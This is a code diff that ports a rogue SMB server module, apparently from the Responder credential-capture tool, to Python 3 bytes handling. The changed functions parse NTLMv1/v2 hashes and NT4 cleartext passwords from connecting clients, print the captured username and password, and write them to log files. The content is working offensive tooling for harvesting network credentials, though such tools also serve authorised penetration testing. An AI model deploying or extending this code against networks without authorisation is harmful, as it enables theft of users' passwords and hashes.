@@ -153,7 +153,7 @@ def ParseLMNTHash(data, client, Challenge):  # Parse SMB NTLMv1/v2
 			'type': 'NTLMv2', 
 			'client': client, 
 			'user': Domain+'\\'+Username, 
-			'hash': NtHash, 
+			'hash': NtHash.decode('latin-1'), 
 			'fullhash': WriteHash,
 		})
 
@@ -166,26 +166,29 @@ def ParseLMNTHash(data, client, Challenge):  # Parse SMB NTLMv1/v2
 			'type': 'NTLMv1', 
 			'client': client, 
 			'user': Domain+'\\'+Username, 
-			'hash': NtHash, 
+			'hash': NtHash.decode('latin-1'), 
 			'fullhash': WriteHash,
 		})
 
 def IsNT4ClearTxt(data, client):
 	HeadLen = 36
 
-	if data[14:16] == "\x03\x80":
-		SmbData = data[HeadLen+14:]
-		WordCount = data[HeadLen]
-		ChainedCmdOffset = data[HeadLen+1]
+	try:
+		if data[14:16] == b"\x03\x80":
+			SmbData = data[HeadLen+14:]
+			WordCount = data[HeadLen:HeadLen+1]
+			ChainedCmdOffset = data[HeadLen+1:HeadLen+2]
 
-		if ChainedCmdOffset == "\x75" or ChainedCmdOffset == 117:
-			PassLen = struct.unpack('<H',data[HeadLen+15:HeadLen+17])[0]
+			if ChainedCmdOffset == b"\x75":
+				PassLen = struct.unpack('<H',data[HeadLen+15:HeadLen+17])[0]
 
-			if PassLen > 2:
-				Password = data[HeadLen+30:HeadLen+30+PassLen].replace("\x00","")
-				User = ''.join(tuple(data[HeadLen+30+PassLen:].split('\x00\x00\x00'))[:1]).replace("\x00","")
-				print(text("[SMB] Clear Text Credentials: %s:%s" % (User,Password)))
-				WriteData(settings.Config.SMBClearLog % client, User+":"+Password, User+":"+Password)
+				if PassLen > 2:
+					Password = data[HeadLen+30:HeadLen+30+PassLen].replace(b"\x00", b"").decode("latin-1")
+					User = data[HeadLen+30+PassLen:].split(b"\x00\x00\x00", 1)[0].replace(b"\x00", b"").decode("latin-1")
+					print(text("[SMB] Clear Text Credentials: %s:%s" % (User,Password)))
+					WriteData(settings.Config.SMBClearLog % client, User+":"+Password, User+":"+Password)
+	except Exception:
+		pass
 
 
 class SMB1(BaseRequestHandler):  # SMB1 & SMB2 Server class, NTLMSSP
@@ -320,7 +323,7 @@ class SMB1(BaseRequestHandler):  # SMB1 & SMB2 Server class, NTLMSSP
 
 				if data[8:10] == b"\x75\x00" and data[4:5] == b"\xff":  # Tree Connect AndX Request
 					ParseShare(data)
-					Header = SMBHeader(cmd="\x75",flag1="\x88", flag2="\x01\xc8", errorcode="\x00\x00\x00\x00", pid=pidcalc(NetworkRecvBufferPython2or3(data)), tid=chr(randrange(256))+chr(randrange(256)), uid=uidcalc(data), mid=midcalc(NetworkRecvBufferPython2or3(data)))
+					Header = SMBHeader(cmd="\x75",flag1="\x88", flag2="\x01\xc8", errorcode="\x00\x00\x00\x00", pid=pidcalc(NetworkRecvBufferPython2or3(data)), tid=chr(randrange(256))+chr(randrange(256)), uid=uidcalc(NetworkRecvBufferPython2or3(data)), mid=midcalc(NetworkRecvBufferPython2or3(data)))
 					Body = SMBTreeData()
 					Body.calculate()
 
